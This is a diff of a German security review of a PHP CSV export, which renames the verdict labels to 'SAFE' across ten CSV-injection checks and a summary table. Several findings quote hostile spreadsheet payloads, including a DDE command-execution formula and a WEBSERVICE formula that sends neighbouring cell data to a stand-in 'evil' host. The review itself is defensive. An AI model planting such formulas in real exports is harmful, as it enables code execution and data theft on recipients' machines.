@@ -107,73 +107,73 @@ Halten Sie die Neutralisierung in der Exportschicht (ein kleines `CsvWriter`-Val
 
 ## Schwachstellenbewertung
 
-### V-01 — Formel-Injection via führendem `=` ✅ SICHER
+### V-01 — Formel-Injection via führendem `=` ✅ SAFE
 
 **Risiko**: Ein gespeicherter Wert wie `=1+1` oder `=HYPERLINK(...)` wird ausgeführt, wenn die CSV geöffnet wird.
-**Befund**: SICHER — `neutralizeCsvCell()` stellt `'` voran, sodass die Zelle als Text gerendert wird (`'=1+1`).
+**Befund**: SAFE — `neutralizeCsvCell()` stellt `'` voran, sodass die Zelle als Text gerendert wird (`'=1+1`).
 
 ---
 
-### V-02 — DDE-Befehlsausführung (`=cmd|...`) ✅ SICHER
+### V-02 — DDE-Befehlsausführung (`=cmd|...`) ✅ SAFE
 
 **Risiko**: `=cmd|'/c calc'!A0` löst DDE aus und kann einen lokalen Befehl ausführen.
-**Befund**: SICHER — der Payload beginnt mit `=` und ist nicht numerisch, also wird ihm ein `'` vorangestellt (`"'=cmd|'/c calc'!A0"`).
+**Befund**: SAFE — der Payload beginnt mit `=` und ist nicht numerisch, also wird ihm ein `'` vorangestellt (`"'=cmd|'/c calc'!A0"`).
 
 ---
 
-### V-03 — Datenexfiltration via `WEBSERVICE`/`HYPERLINK` ✅ SICHER
+### V-03 — Datenexfiltration via `WEBSERVICE`/`HYPERLINK` ✅ SAFE
 
 **Risiko**: `=WEBSERVICE("https://evil/?"&A1)` leakt benachbarte Zellen, manchmal ohne Klick.
-**Befund**: SICHER — identisch neutralisiert; das führende `=` wird entschärft, bevor der Funktionsname erreicht wird.
+**Befund**: SAFE — identisch neutralisiert; das führende `=` wird entschärft, bevor der Funktionsname erreicht wird.
 
 ---
 
-### V-04 — Führende `+`, `-`, `@`-Auslöser ✅ SICHER
+### V-04 — Führende `+`, `-`, `@`-Auslöser ✅ SAFE
 
 **Risiko**: Excel wertet auch Zellen aus, die mit `+`, `-` und `@` beginnen.
-**Befund**: SICHER — alle drei sind in der `$dangerous`-Menge; `+budget` → `'+budget`, `@home` → `'@home`.
+**Befund**: SAFE — alle drei sind in der `$dangerous`-Menge; `+budget` → `'+budget`, `@home` → `'@home`.
 
 ---
 
-### V-05 — Tabulator-/Wagenrücklauf-Präfix-Umgehung ✅ SICHER
+### V-05 — Tabulator-/Wagenrücklauf-Präfix-Umgehung ✅ SAFE
 
 **Risiko**: Ein führendes `\t` oder `\r` wird von einigen Parsern entfernt und legt darunter ein `=` frei (`\t=1+1`).
-**Befund**: SICHER — `\t` und `\r` sind selbst in der `$dangerous`-Menge, sodass der Zelle ein `'` vorangestellt wird, bevor irgendetwas entfernt wird.
+**Befund**: SAFE — `\t` und `\r` sind selbst in der `$dangerous`-Menge, sodass der Zelle ein `'` vorangestellt wird, bevor irgendetwas entfernt wird.
 
 ---
 
-### V-06 — Spaltenumbruch via Komma / Anführungszeichen / Zeilenumbruch ✅ SICHER
+### V-06 — Spaltenumbruch via Komma / Anführungszeichen / Zeilenumbruch ✅ SAFE
 
 **Risiko**: Ein Wert wie `a,b` oder ein eingebettetes `"`/Zeilenumbruch verschiebt Daten in die falschen Spalten (strukturelle Injection).
-**Befund**: SICHER — `fputcsv(..., escape: '')` wendet RFC-4180-Quoting an (`"a,b"`, `"he said ""hi"""`).
+**Befund**: SAFE — `fputcsv(..., escape: '')` wendet RFC-4180-Quoting an (`"a,b"`, `"he said ""hi"""`).
 
 ---
 
-### V-07 — `Content-Disposition`-Dateiname-Header-Injection ✅ SICHER
+### V-07 — `Content-Disposition`-Dateiname-Header-Injection ✅ SAFE
 
 **Risiko**: Ein benutzergesteuerter Exportname, der `\r\n` enthält, schleust zusätzliche Antwort-Header ein.
-**Befund**: SICHER — der Dateiname wird durch `preg_replace('/[\r\n"]/', '', ...)` geleitet, bevor er in den Header gesetzt wird.
+**Befund**: SAFE — der Dateiname wird durch `preg_replace('/[\r\n"]/', '', ...)` geleitet, bevor er in den Header gesetzt wird.
 
 ---
 
-### V-08 — Content-Sniffing / Inline-Rendering ✅ SICHER
+### V-08 — Content-Sniffing / Inline-Rendering ✅ SAFE
 
 **Risiko**: Ohne `attachment` kann ein Browser die CSV als HTML rendern und eingebettetes Markup ausführen.
-**Befund**: SICHER — `Content-Type: text/csv` + `Content-Disposition: attachment` erzwingen einen Download.
+**Befund**: SAFE — `Content-Type: text/csv` + `Content-Disposition: attachment` erzwingen einen Download.
 
 ---
 
-### V-09 — Legitime negative Zahlen verstümmelt ✅ SICHER (Korrektheit)
+### V-09 — Legitime negative Zahlen verstümmelt ✅ SAFE (Korrektheit)
 
 **Risiko**: Übereifrige Neutralisierung verwandelt `-50` in den Text `'-50` und verfälscht nachgelagerte Summen.
-**Befund**: SICHER — der `!is_numeric()`-Schutz lässt wohlgeformte Zahlen (`-50`, `+1`, `-5e3`) unverändert passieren.
+**Befund**: SAFE — der `!is_numeric()`-Schutz lässt wohlgeformte Zahlen (`-50`, `+1`, `-5e3`) unverändert passieren.
 
 ---
 
-### V-10 — Abwehrzentralisierung ✅ SICHER
+### V-10 — Abwehrzentralisierung ✅ SAFE
 
 **Risiko**: Wird CSV in jedem Handler ad hoc erzeugt, kann die Neutralisierung an einem Endpunkt vergessen werden.
-**Befund**: SICHER (by design) — die Neutralisierung liegt in einer einzigen Exportschicht und wird per `array_map` angewendet, sodass jede Spalte jedes Exports abgedeckt ist.
+**Befund**: SAFE (by design) — die Neutralisierung liegt in einer einzigen Exportschicht und wird per `array_map` angewendet, sodass jede Spalte jedes Exports abgedeckt ist.
 
 ---
 
@@ -181,18 +181,18 @@ Halten Sie die Neutralisierung in der Exportschicht (ein kleines `CsvWriter`-Val
 
 | ID | Schwachstelle | Befund |
 |----|---------------|---------|
-| V-01 | Formel-Injection (`=`) | ✅ SICHER |
-| V-02 | DDE-Befehlsausführung | ✅ SICHER |
-| V-03 | `WEBSERVICE`/`HYPERLINK`-Exfiltration | ✅ SICHER |
-| V-04 | `+` / `-` / `@`-Auslöser | ✅ SICHER |
-| V-05 | Tabulator- / CR-Präfix-Umgehung | ✅ SICHER |
-| V-06 | Spaltenverschiebung durch Komma / Anführungszeichen / Zeilenumbruch | ✅ SICHER |
-| V-07 | Dateiname-Header-Injection | ✅ SICHER |
-| V-08 | Content-Sniffing / Inline-Render | ✅ SICHER |
-| V-09 | Verstümmelung negativer Zahlen | ✅ SICHER |
-| V-10 | Abwehrzentralisierung | ✅ SICHER |
+| V-01 | Formel-Injection (`=`) | ✅ SAFE |
+| V-02 | DDE-Befehlsausführung | ✅ SAFE |
+| V-03 | `WEBSERVICE`/`HYPERLINK`-Exfiltration | ✅ SAFE |
+| V-04 | `+` / `-` / `@`-Auslöser | ✅ SAFE |
+| V-05 | Tabulator- / CR-Präfix-Umgehung | ✅ SAFE |
+| V-06 | Spaltenverschiebung durch Komma / Anführungszeichen / Zeilenumbruch | ✅ SAFE |
+| V-07 | Dateiname-Header-Injection | ✅ SAFE |
+| V-08 | Content-Sniffing / Inline-Render | ✅ SAFE |
+| V-09 | Verstümmelung negativer Zahlen | ✅ SAFE |
+| V-10 | Abwehrzentralisierung | ✅ SAFE |
 
-**10 SICHER, 0 EXPONIERT.** Keine kritischen Befunde. Die Regel zum Neutralisieren des führenden Zeichens (mit einem numerischen Schutz) plus RFC-4180-Quoting und eine `attachment`-Download-Antwort schließen die CSV-Injection-Angriffsfläche. Der einzige verbleibende Vorbehalt ist kosmetischer Natur: Das neutralisierende `'` ist in einigen Nicht-Tabellenkalkulations-CSV-Parsern als führendes Apostroph sichtbar — akzeptabel, da die Alternative Codeausführung in der Tabellenkalkulation des Empfängers wäre.
+**10 SAFE, 0 EXPOSED.** Keine kritischen Befunde. Die Regel zum Neutralisieren des führenden Zeichens (mit einem numerischen Schutz) plus RFC-4180-Quoting und eine `attachment`-Download-Antwort schließen die CSV-Injection-Angriffsfläche. Der einzige verbleibende Vorbehalt ist kosmetischer Natur: Das neutralisierende `'` ist in einigen Nicht-Tabellenkalkulations-CSV-Parsern als führendes Apostroph sichtbar — akzeptabel, da die Alternative Codeausführung in der Tabellenkalkulation des Empfängers wäre.
 
 ---
 
